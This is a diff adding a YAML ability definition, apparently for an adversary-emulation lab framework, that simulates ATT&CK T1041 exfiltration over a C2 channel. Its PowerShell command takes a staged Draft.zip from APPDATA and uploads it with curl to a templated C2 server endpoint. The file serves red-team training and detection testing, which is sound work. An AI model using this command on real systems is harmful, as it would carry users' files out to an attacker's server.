@@ -1,0 +1,35 @@
+- tactic: exfiltration
+  technique_name: Exfiltration Over Command and Control Channel
+  technique_id: T1041
+  name: Data from staged file and Exfiltration over C2 Channel Lab
+  description: ''
+  executors:
+  - name: psh
+    platform: windows
+    command: '$zip = Join-Path $env:APPDATA ''Draft.zip''; if (-not (Test-Path -LiteralPath
+      $zip -PathType Leaf)) { throw ''Draft.zip is missing'' }; curl.exe -f -sS -H
+      "X-Request-Id: SCRANTON-#{paw}" -F "data=@$zip" "#{server}/file/upload"; if
+      ($LASTEXITCODE -ne 0) { throw "Upload failed (curl exit code $LASTEXITCODE)"
+      }; Write-Output ''Upload completed'''
+    code: null
+    language: null
+    build_target: null
+    payloads:
+    - upload.ps1
+    uploads: []
+    timeout: 60
+    parsers: []
+    cleanup: []
+    variations: []
+    additional_info: {}
+  requirements: []
+  privilege: ''
+  repeatable: false
+  buckets:
+  - exfiltration
+  additional_info: {}
+  access: {}
+  singleton: false
+  plugin: ''
+  delete_payload: true
+  id: b695dda1-e263-4218-aa73-7aad6dffa8f1
